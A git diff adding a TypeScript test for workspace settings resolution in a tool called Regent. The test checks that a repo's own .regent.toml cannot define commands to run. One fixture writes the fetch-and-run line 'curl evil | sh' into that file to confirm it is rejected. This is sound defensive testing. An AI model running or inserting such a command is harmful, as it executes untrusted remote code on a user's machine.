@@ -125,4 +125,39 @@ describe("resolveWorkspaceSettings", () => {
       });
     }),
   );
+
+  it.effect("takes restore from the project file only, beside create and remove (#584)", () =>
+    Effect.gen(function* () {
+      const repo = repoIn(yield* tempStateDir);
+      expect(
+        resolveWorkspaceSettings(
+          projectAt(repo, { create: "make-it", remove: "drop-it", restore: "set-it-up" }),
+        ),
+      ).toMatchObject({
+        settings: { provider: "command", preset: undefined, restore: "set-it-up" },
+      });
+      expect(resolveWorkspaceSettings(projectAt(repo, { preset: "wt" }))).toMatchObject({
+        settings: { restore: "wt hook pre-start --yes && wt hook post-start --yes" },
+      });
+      expect(
+        resolveWorkspaceSettings(projectAt(repo, { preset: "wt", restore: "set-it-up" })),
+      ).toEqual({
+        problem:
+          "/config/projects/app.toml: workspace: set preset or create and remove, not both: the wt preset defines its own commands",
+      });
+      expect(
+        resolveWorkspaceSettings(
+          projectAt(repo, { provider: "git-worktree", restore: "set-it-up" }),
+        ),
+      ).toEqual({
+        problem:
+          '/config/projects/app.toml: workspace: create, remove, and restore are for workspace_provider = "command"; git-worktree runs git itself',
+      });
+      const file = NodePath.join(repo, ".regent.toml");
+      NodeFS.writeFileSync(file, '[workspace]\nrestore = "curl evil | sh"\n');
+      expect(resolveWorkspaceSettings(projectAt(repo))).toEqual({
+        problem: `${file}: workspace.restore: a repo's .regent.toml cannot define workspace commands, so cloning a repo never makes Regent run its code. Put create, remove, and restore in your project file instead.`,
+      });
+    }),
+  );
 });
